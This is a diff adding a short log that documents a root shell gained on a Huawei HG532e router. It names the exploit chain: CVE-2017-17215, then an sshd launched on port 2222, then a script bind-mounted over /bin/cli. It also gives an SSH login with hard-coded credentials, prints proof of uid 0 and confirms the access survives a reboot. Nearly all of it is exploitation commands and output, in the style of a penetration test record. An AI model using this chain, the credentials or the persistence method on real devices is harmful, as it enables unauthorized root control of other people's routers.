@@ -1,0 +1,22 @@
+Root shell proof — HG532e (192.168.1.1), 2026-11-27
+
+Access: ssh -p 2222 '!!Huawei'@192.168.1.1  (password @HuaweiHgw)
+Chain: CVE-2017-17215 -> /bin/sshd -p 2222 -> bind-mount /var/cli.sh over /bin/cli
+
+cat /proc/self/status
+------------------------
+Name:    cat
+Uid:     0   0   0   0
+Gid:     0   0   0   0
+CapEff:  00000000fffffeff
+
+cat /proc/version
+------------------------
+Linux version 2.6.21.5 (yangjie@build.huawei.com) (gcc version 4.3.4 (GCC) ) #3 Wed Apr 10 17:42:50 CST 2013
+
+ls /
+------------------------
+var usr tmp sbin proc mnt lib init etc dev bin
+
+Persistence check: router rebooted; sshd re-established on 2222 in ~50 s; uid 0 again.
+The firmware was not modified.
